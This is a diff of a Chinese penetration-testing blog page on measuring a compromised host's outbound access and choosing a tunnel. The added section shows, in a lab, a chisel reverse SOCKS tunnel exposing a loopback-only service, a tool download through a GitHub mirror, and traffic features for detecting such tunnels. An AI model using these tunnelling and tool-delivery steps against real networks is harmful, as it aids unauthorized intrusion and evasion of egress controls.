@@ -13,12 +13,13 @@
 <span class=art__sep>·</span>
 <time datetime=2026-12-02>2026-12-02</time>
 <span class=art__sep>·</span>
-<span>5 分钟</span></div><h1 class=art__title>目标不出网：先测出口，再选隧道</h1><p class=art__desc>不出网分四种：全断、只放 DNS、只放 HTTP、只能走认证代理。先测清出口能力，再决定用 DNS 隧道、HTTP 隧道还是正向连接，附 Linux/Windows 探测命令与无上传权限时的工具落地方式。</p><div class=art__tags><a class=art__tag href=/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/>内网渗透</a>
+<span>8 分钟</span></div><p class=art__verified><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M20 6 9 17l-5-5"/></svg>
+命令实测于 实测 · chisel R:socks 把目标 127.0.0.1 服务送出，直连 000 / 隧道 200</p><h1 class=art__title>目标不出网：先测出口，再选隧道</h1><p class=art__desc>不出网分四种：全断、只放 DNS、只放 HTTP、只能走认证代理。先测清出口能力，再决定用 DNS 隧道、HTTP 隧道还是正向连接，附 Linux/Windows 探测命令与无上传权限时的工具落地方式。</p><div class=art__tags><a class=art__tag href=/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/>内网渗透</a>
 <a class=art__tag href=/tags/%E5%87%BA%E7%BD%91%E6%8E%A2%E6%B5%8B/>出网探测</a>
 <a class=art__tag href=/tags/%E9%9A%A7%E9%81%93/>隧道</a>
 <a class=art__tag href=/tags/%E4%BB%A3%E7%90%86/>代理</a>
 <a class=art__tag href=/tags/opsec/>OPSEC</a></div><details class=tocm><summary class=tocm__sum><span>本篇目录</span>
-<span class=tocm__n>8 节</span></summary><nav class=tocm__list><a class=tocm__link href=#%e4%b8%80%e5%9b%9b%e7%a7%8d%e5%87%ba%e5%8f%a3%e5%bd%a2%e6%80%81><span class=tocm__no>01</span>
+<span class=tocm__n>9 节</span></summary><nav class=tocm__list><a class=tocm__link href=#%e4%b8%80%e5%9b%9b%e7%a7%8d%e5%87%ba%e5%8f%a3%e5%bd%a2%e6%80%81><span class=tocm__no>01</span>
 <span>一、四种出口形态</span>
 </a><a class=tocm__link href=#%e4%ba%8c%e7%ac%ac%e4%b8%80%e6%ad%a5%e6%b5%8b%e5%87%ba%e5%8f%a3><span class=tocm__no>02</span>
 <span>二、第一步：测出口</span>
@@ -33,7 +34,9 @@
 </a><a class=tocm__link href=#%e5%b8%b8%e8%a7%81%e9%97%ae%e9%a2%98><span class=tocm__no>07</span>
 <span>常见问题</span>
 </a><a class=tocm__link href=#%e5%b0%8f%e7%bb%93><span class=tocm__no>08</span>
-<span>小结</span></a></nav></details><div class=prose id=prose><p><strong>只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。</strong></p><p>拿到一台机器的 shell，第一件事不是提权，是<strong>测它能不能出网</strong>。出网能力决定了后面所有动作：能不能反弹、能不能传工具、要不要走隧道、值不值得继续。</p><p>很多文章直接给隧道工具，却没讲怎么判断该用哪个。顺序反了。</p><h2 id=一四种出口形态>一、四种出口形态</h2><div class=table-wrap><table><thead><tr><th>形态</th><th>表现</th><th>可用方案</th></tr></thead><tbody><tr><td>完全无外联</td><td>任何协议都不通</td><td>只能正向连接、供应链或物理介质</td></tr><tr><td>只放 DNS</td><td>能解析外部域名，TCP 全断</td><td>DNS 隧道（iodine/dnscat2）</td></tr><tr><td>只放 HTTP(S)</td><td>能访问 80/443</td><td>HTTP 隧道、WebShell、反向代理</td></tr><tr><td>走认证代理</td><td>必须经代理才能出网</td><td>代理链、隧道工具配置上游代理</td></tr></tbody></table></div><p>先归类，再选工具。用错方案不是慢一点，是根本连不上。</p><h2 id=二第一步测出口>二、第一步：测出口</h2><h3 id=linux>Linux</h3><figure class=codeblock data-lang=Shell><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=c1># 1. ICMP</span>
+<span>小结</span>
+</a><a class=tocm__link href=#%e5%ae%9e%e6%b5%8b%e5%86%85%e7%bd%91%e5%8f%aa%e8%83%bd%e5%87%ba%e7%bd%91%e4%b8%8d%e8%83%bd%e5%85%a5%e7%ab%99%e6%97%b6%e6%80%8e%e4%b9%88%e6%8a%8a%e6%9c%8d%e5%8a%a1%e5%8f%8d%e5%90%91%e9%80%81%e5%87%ba%e5%8e%bb><span class=tocm__no>09</span>
+<span>实测：内网只能出网、不能入站时，怎么把服务&amp;quot;反向&amp;quot;送出去</span></a></nav></details><div class=prose id=prose><p><strong>只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。</strong></p><p>拿到一台机器的 shell，第一件事不是提权，是<strong>测它能不能出网</strong>。出网能力决定了后面所有动作：能不能反弹、能不能传工具、要不要走隧道、值不值得继续。</p><p>很多文章直接给隧道工具，却没讲怎么判断该用哪个。顺序反了。</p><h2 id=一四种出口形态>一、四种出口形态</h2><div class=table-wrap><table><thead><tr><th>形态</th><th>表现</th><th>可用方案</th></tr></thead><tbody><tr><td>完全无外联</td><td>任何协议都不通</td><td>只能正向连接、供应链或物理介质</td></tr><tr><td>只放 DNS</td><td>能解析外部域名，TCP 全断</td><td>DNS 隧道（iodine/dnscat2）</td></tr><tr><td>只放 HTTP(S)</td><td>能访问 80/443</td><td>HTTP 隧道、WebShell、反向代理</td></tr><tr><td>走认证代理</td><td>必须经代理才能出网</td><td>代理链、隧道工具配置上游代理</td></tr></tbody></table></div><p>先归类，再选工具。用错方案不是慢一点，是根本连不上。</p><h2 id=二第一步测出口>二、第一步：测出口</h2><h3 id=linux>Linux</h3><figure class=codeblock data-lang=Shell><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=c1># 1. ICMP</span>
 </span></span><span class=line><span class=ln> 2</span><span class=cl>ping -c <span class=m>2</span> -W <span class=m>2</span> 8.8.8.8
 </span></span><span class=line><span class=ln> 3</span><span class=cl>
 </span></span><span class=line><span class=ln> 4</span><span class=cl><span class=c1># 2. TCP 443 / 80（不依赖 nc 的写法）</span>
@@ -89,7 +92,26 @@
 说明边界只放了 ICMP，或者中间有设备回 ICMP 但实际丢弃 TCP。以 TCP 测试为准，别用 ping 判断出网。</p><p><strong>DNS 能解析，但隧道连不上？</strong>
 两种可能：一是只允许内网递归，外部权威收不到查询；二是出口只放 A 记录，TXT/NS 被过滤。分别用 <code>dig TXT</code> 和自建权威日志验证。</p><p><strong>代理需要认证怎么办？</strong>
 隧道工具大多支持上游代理参数，把认证信息配进去即可。注意代理日志会记录你的访问，测试前确认授权范围包含代理。</p><p><strong>完全不出网还有必要继续吗？</strong>
-看目标价值。如果只是普通办公终端，投入产出比很低；如果是核心区跳板，值得走正向连接或供应链。先评估，再决定。</p><h2 id=小结>小结</h2><p>不出网不是“没法打”，是<strong>通道选错了</strong>。顺序永远是：测 ICMP/TCP/DNS/代理 → 归类出口形态 → 选带宽和隐蔽性匹配的方案 → 再考虑工具怎么落地。</p><p>最容易被忽略的一步是验证 DNS 是否真的出网——很多“DNS 隧道失败”不是工具问题，是根本没放出去。</p><p>延伸阅读：<a class=link href=/p/dns-tunneling-iodine-dnscat2/>DNS 隧道</a> · <a class=link href=/p/icmp-tunneling-ptunnel-icmpsh/>ICMP 隧道</a> · <a class=link href=/p/ssh-tunnel-intranet-proxy-practice/>SSH 隧道</a> · <a class=link href=/p/frp-tunnel-proxy-setup/>frp 隧道</a> · <a class=link href=/p/multi-hop-proxy-pivoting/>内网多级代理</a></p></div><footer class=art__foot><div class=art__meta2><span class=art__meta2-k>难度</span><span class="badge diff-3">实战</span></div><div class=art__lic><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M9 9h6v6H9z"/></svg>
+看目标价值。如果只是普通办公终端，投入产出比很低；如果是核心区跳板，值得走正向连接或供应链。先评估，再决定。</p><h2 id=小结>小结</h2><p>不出网不是“没法打”，是<strong>通道选错了</strong>。顺序永远是：测 ICMP/TCP/DNS/代理 → 归类出口形态 → 选带宽和隐蔽性匹配的方案 → 再考虑工具怎么落地。</p><p>最容易被忽略的一步是验证 DNS 是否真的出网——很多“DNS 隧道失败”不是工具问题，是根本没放出去。</p><h2 id=实测内网只能出网不能入站时怎么把服务反向送出去>实测：内网只能出网、不能入站时，怎么把服务"反向"送出去</h2><p><strong>场景设定很具体：目标机器能主动连外网，但外面连不进来。</strong></p><p>这种环境下所有正向隧道（<code>ssh -L</code>、端口映射）全部失效——<strong>你必须让目标自己把通道建出去。</strong></p><p><strong>① 先证明"外面进不来"：在目标上起一个只绑回环的服务</strong></p><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>$ python3 -m http.server 9999 --bind 127.0.0.1
+</span></span><span class=line><span class=cl>$ ss -tln | grep 9999
+</span></span><span class=line><span class=cl>LISTEN 0  5  127.0.0.1:9999  0.0.0.0:*</span></span></code></pre></div></figure><p><strong><code>127.0.0.1:9999</code> 意味着只有本机能访问。</strong> 从外部直连验证：</p><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>$ curl http://192.168.31.224:9999/
+</span></span><span class=line><span class=cl>direct: 000        ← 连不上，符合预期</span></span></code></pre></div></figure><p><strong>② 从目标主动连出来：chisel 反向模式</strong></p><figure class=codeblock data-lang=Shell><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=cl><span class=c1># 公网侧（我是 Mac，充当 VPS）</span>
+</span></span><span class=line><span class=cl>$ chisel server -p <span class=m>9310</span> --reverse --auth lab:lab123
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=c1># 目标侧（内网 Kali）</span>
+</span></span><span class=line><span class=cl>$ chisel client --auth lab:lab123 192.168.31.222:9310 R:socks
+</span></span><span class=line><span class=cl>2026/12/04 17:39:58 client: Connecting to ws://192.168.31.222:9310
+</span></span><span class=line><span class=cl>2026/12/04 17:39:58 client: Connected <span class=o>(</span>Latency 6.42235ms<span class=o>)</span></span></span></code></pre></div></figure><p><strong><code>R:socks</code> 这个参数是关键</strong>——它表示"<strong>在服务端</strong>开一个 SOCKS5 代理"。注意是 <code>R:</code>（remote），不是默认的本地转发。</p><div class=table-wrap><table><thead><tr><th>写法</th><th>通道建在哪</th><th>谁去连</th><th>用途</th></tr></thead><tbody><tr><td><code>1080:socks</code></td><td><strong>客户端本地</strong></td><td>客户端</td><td>客户端访问服务端网络</td></tr><tr><td><strong><code>R:socks</code></strong></td><td><strong>服务端</strong></td><td>服务端</td><td><strong>服务端访问客户端网络</strong> ← 出网受限时用这个</td></tr></tbody></table></div><p><strong>③ 从外面经隧道访问那个"只有本机能访问"的服务：</strong></p><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>$ curl --socks5 127.0.0.1:1080 http://127.0.0.1:9999/
+</span></span><span class=line><span class=cl>via-tunnel: 200
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>&lt;!DOCTYPE HTML&gt;
+</span></span><span class=line><span class=cl>&lt;html lang=&#34;en&#34;&gt;
+</span></span><span class=line><span class=cl>&lt;title&gt;Directory listing for /&lt;/title&gt;</span></span></code></pre></div></figure><p><strong>同一台服务，直连 <code>000</code>、走隧道 <code>200</code>。这就是全部证据。</strong></p><p><strong>为什么 <code>127.0.0.1:9999</code> 在隧道里能通？</strong> 因为 <strong>SOCKS 请求是由目标侧发起的</strong>——"<code>127.0.0.1</code>" 在目标的网络命名空间里解析，正好命中那个只绑回环的服务。</p><p><strong>④ 这一条通了，意味着什么</strong></p><div class=table-wrap><table><thead><tr><th>能力</th><th>是否具备</th></tr></thead><tbody><tr><td>目标能主动出网（TCP）</td><td>✅ 必需前提</td></tr><tr><td>目标能被外部直连</td><td>❌ 不需要</td></tr><tr><td>隧道流量看起来像什么</td><td><strong>一条长连 WebSocket（ws://）</strong></td></tr><tr><td>需要目标上有编译环境</td><td>❌ 单个静态二进制</td></tr></tbody></table></div><p><strong>这就是"出网受限"环境下最实用的形态</strong>：不需要开放任何入站端口，防火墙的出站策略只要放行 443/80 就够。</p><p><strong>⑤ 实测里最卡的一步：下载不到工具</strong></p><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>$ curl -sI https://github.com
+</span></span><span class=line><span class=cl>（超时）
+</span></span><span class=line><span class=cl>$ curl -L .../chisel_1.10.1_linux_amd64.gz
+</span></span><span class=line><span class=cl>release:000 0B        ← 直连失败</span></span></code></pre></div></figure><p><strong>换成镜像后立刻成功：</strong></p><figure class=codeblock data-lang="终端 / 文本"><div class=highlight><pre tabindex=0 class=chroma><code class=language-text data-lang=text><span class=line><span class=cl>$ curl -sL -o chisel.gz &#34;https://ghfast.top/https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_linux_amd64.gz&#34;
+</span></span><span class=line><span class=cl>3888423 bytes</span></span></code></pre></div></figure><p><strong>3.8 MB，一次成功。</strong> 这条不是技巧而是现实：<strong>内网环境里"工具怎么运进去"往往比"工具怎么用"更花时间</strong>——所以真实行动里用的都是单文件静态二进制，不是需要 <code>apt install</code> 的包。</p><p><strong>⑥ 检测点：这种隧道在流量上长什么样</strong></p><div class=table-wrap><table><thead><tr><th>特征</th><th>说明</th></tr></thead><tbody><tr><td><strong>长时间保持的 WebSocket 连接</strong></td><td>chisel 默认走 <code>ws://</code>，心跳固定间隔</td></tr><tr><td>出站到单一 IP 的持续连接</td><td>不像浏览器的多域名并发</td></tr><tr><td>传输大小与业务不匹配</td><td>一个"看网页"的进程持续几十 MB</td></tr><tr><td>客户端 UA 异常</td><td>自定义 TLS/WS 客户端，指纹不像浏览器</td></tr></tbody></table></div><p><strong>最有效的判据是"时长 × 稳定间隔"</strong>：正常业务的连接是短促的、有起伏的；隧道是"一条线拉到底"的。</p><p><strong>⑦ 和正向隧道怎么选（一句话判断）</strong></p><blockquote><p><strong>目标能被外面连到 → 用正向（<code>ssh -L</code> / <code>-D</code>）；目标只能出网 → 用反向（<code>chisel R:</code> / <code>frp</code>）。</strong></p></blockquote><p><strong>这次两个都实测过了</strong>：正向那条在<a class=link href=/p/multi-hop-proxy-pivoting/>内网多级代理</a>里验证过源 IP 变化，反向这条在上面验证了"回环服务被送出去"。</p><p><strong>判据统一是一条：从另一端能不能访问到"原本访问不到的东西"。</strong>
+延伸阅读：<a class=link href=/p/dns-tunneling-iodine-dnscat2/>DNS 隧道</a> · <a class=link href=/p/icmp-tunneling-ptunnel-icmpsh/>ICMP 隧道</a> · <a class=link href=/p/ssh-tunnel-intranet-proxy-practice/>SSH 隧道</a> · <a class=link href=/p/frp-tunnel-proxy-setup/>frp 隧道</a> · <a class=link href=/p/multi-hop-proxy-pivoting/>内网多级代理</a></p></div><footer class=art__foot><div class=art__meta2><span class=art__meta2-k>难度</span><span class="badge diff-3">实战</span></div><div class=art__lic><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M9 9h6v6H9z"/></svg>
 <span>本站内容仅用于授权测试环境下的安全学习。转载需署名作者并注明出处。</span></div><nav class=art__nav aria-label=前后篇><a class=navcard href=/p/origin-ip-discovery-behind-cdn/><span class=navcard__d>前一篇</span>
 <span class=navcard__t>CDN 后面的真实 IP：七条线索与交叉验证</span>
 </a><a class="navcard navcard--next" href=/p/security-device-selection-matrix/><span class=navcard__d>后一篇</span>
@@ -104,7 +126,7 @@
 </a><a class=navcard href=/p/c2-persistence-detection-tradecraft/><span class=navcard__d>内网渗透</span>
 <span class=navcard__t>C2 持久化：六种常见位置与对应检测</span>
 </a><a class=navcard href=/p/dns-tunneling-iodine-dnscat2/><span class=navcard__d>内网渗透</span>
-<span class=navcard__t>DNS 隧道：什么场景能用、iodine 与 dnscat2 怎么选</span></a></nav></section></footer></article><aside class=toc aria-label=本篇目录 data-toc-root><p class=toc__label>本篇目录<span class=toc__n>16</span></p><nav class=toc__list><a class=toc__link href=#%e4%b8%80%e5%9b%9b%e7%a7%8d%e5%87%ba%e5%8f%a3%e5%bd%a2%e6%80%81 data-toc-target=一四种出口形态 aria-current=true><span class=toc__no>01</span>
+<span class=navcard__t>DNS 隧道：什么场景能用、iodine 与 dnscat2 怎么选</span></a></nav></section></footer></article><aside class=toc aria-label=本篇目录 data-toc-root><p class=toc__label>本篇目录<span class=toc__n>17</span></p><nav class=toc__list><a class=toc__link href=#%e4%b8%80%e5%9b%9b%e7%a7%8d%e5%87%ba%e5%8f%a3%e5%bd%a2%e6%80%81 data-toc-target=一四种出口形态 aria-current=true><span class=toc__no>01</span>
 <span class=toc__txt>一、四种出口形态</span>
 </a><a class=toc__link href=#%e4%ba%8c%e7%ac%ac%e4%b8%80%e6%ad%a5%e6%b5%8b%e5%87%ba%e5%8f%a3 data-toc-target=二第一步测出口><span class=toc__no>02</span>
 <span class=toc__txt>二、第一步：测出口</span>
@@ -120,21 +142,23 @@
 <span class=toc__txt>常见问题</span>
 </a><a class=toc__link href=#%e5%b0%8f%e7%bb%93 data-toc-target=小结><span class=toc__no>08</span>
 <span class=toc__txt>小结</span>
-</a><a class="toc__link toc__link--h3" href=#-%e5%80%9f%e9%81%93%e5%b7%b2%e6%9c%89%e9%80%9a%e9%81%93 data-toc-target=-借道已有通道><span class=toc__no>09</span>
+</a><a class=toc__link href=#%e5%ae%9e%e6%b5%8b%e5%86%85%e7%bd%91%e5%8f%aa%e8%83%bd%e5%87%ba%e7%bd%91%e4%b8%8d%e8%83%bd%e5%85%a5%e7%ab%99%e6%97%b6%e6%80%8e%e4%b9%88%e6%8a%8a%e6%9c%8d%e5%8a%a1%e5%8f%8d%e5%90%91%e9%80%81%e5%87%ba%e5%8e%bb data-toc-target=实测内网只能出网不能入站时怎么把服务反向送出去><span class=toc__no>09</span>
+<span class=toc__txt>实测：内网只能出网、不能入站时，怎么把服务&amp;quot;反向&amp;quot;送出去</span>
+</a><a class="toc__link toc__link--h3" href=#-%e5%80%9f%e9%81%93%e5%b7%b2%e6%9c%89%e9%80%9a%e9%81%93 data-toc-target=-借道已有通道><span class=toc__no>10</span>
 <span class=toc__txt>③ 借道已有通道</span>
-</a><a class="toc__link toc__link--h3" href=#-%e5%88%86%e7%89%87%e5%86%99%e5%85%a5 data-toc-target=-分片写入><span class=toc__no>10</span>
+</a><a class="toc__link toc__link--h3" href=#-%e5%88%86%e7%89%87%e5%86%99%e5%85%a5 data-toc-target=-分片写入><span class=toc__no>11</span>
 <span class=toc__txt>② 分片写入</span>
-</a><a class="toc__link toc__link--h3" href=#-%e6%ad%a3%e5%90%91%e8%bf%9e%e6%8e%a5 data-toc-target=-正向连接><span class=toc__no>11</span>
+</a><a class="toc__link toc__link--h3" href=#-%e6%ad%a3%e5%90%91%e8%bf%9e%e6%8e%a5 data-toc-target=-正向连接><span class=toc__no>12</span>
 <span class=toc__txt>④ 正向连接</span>
-</a><a class="toc__link toc__link--h3" href=#-%e7%b3%bb%e7%bb%9f%e8%87%aa%e5%b8%a6%e4%b8%8b%e8%bd%bd%e5%99%a8 data-toc-target=-系统自带下载器><span class=toc__no>12</span>
+</a><a class="toc__link toc__link--h3" href=#-%e7%b3%bb%e7%bb%9f%e8%87%aa%e5%b8%a6%e4%b8%8b%e8%bd%bd%e5%99%a8 data-toc-target=-系统自带下载器><span class=toc__no>13</span>
 <span class=toc__txt>① 系统自带下载器</span>
-</a><a class="toc__link toc__link--h3" href=#linux data-toc-target=linux><span class=toc__no>13</span>
+</a><a class="toc__link toc__link--h3" href=#linux data-toc-target=linux><span class=toc__no>14</span>
 <span class=toc__txt>Linux</span>
-</a><a class="toc__link toc__link--h3" href=#windows data-toc-target=windows><span class=toc__no>14</span>
+</a><a class="toc__link toc__link--h3" href=#windows data-toc-target=windows><span class=toc__no>15</span>
 <span class=toc__txt>Windows</span>
-</a><a class="toc__link toc__link--h3" href=#%e9%aa%8c%e8%af%81-dns-%e6%98%af%e5%90%a6%e7%9c%9f%e7%9a%84%e5%87%ba%e7%bd%91 data-toc-target=验证-dns-是否真的出网><span class=toc__no>15</span>
+</a><a class="toc__link toc__link--h3" href=#%e9%aa%8c%e8%af%81-dns-%e6%98%af%e5%90%a6%e7%9c%9f%e7%9a%84%e5%87%ba%e7%bd%91 data-toc-target=验证-dns-是否真的出网><span class=toc__no>16</span>
 <span class=toc__txt>验证 DNS 是否真的出网</span>
-</a><a class="toc__link toc__link--h3" href=#%e9%aa%8c%e8%af%81%e4%bb%a3%e7%90%86 data-toc-target=验证代理><span class=toc__no>16</span>
+</a><a class="toc__link toc__link--h3" href=#%e9%aa%8c%e8%af%81%e4%bb%a3%e7%90%86 data-toc-target=验证代理><span class=toc__no>17</span>
 <span class=toc__txt>验证代理</span></a></nav></aside></div><footer class=foot><div class=foot__flow aria-hidden=true><span class=foot__flow-line></span></div><div class=foot__in><div class=foot__row><div class=foot__brand><img class=foot__av src=/img/avatar_hu_14e84bd5e4565321.jpg width=36 height=36 alt><div class=foot__brandtxt><p class=foot__n>SoulJian</p><p class=foot__quote>人生所有的痛苦，皆来自于我执</p></div></div><nav class=foot__nav aria-label=页脚导航><a class=foot__link href=/notes/><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 3H7A2 2 0 005 5v14a2 2 0 002 2h10a2 2 0 002-2V8z"/><path d="M14 3v5h5"/></svg>
 <span>笔记</span>
 </a><a class=foot__link href=/work/><svg class="od-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/></svg>
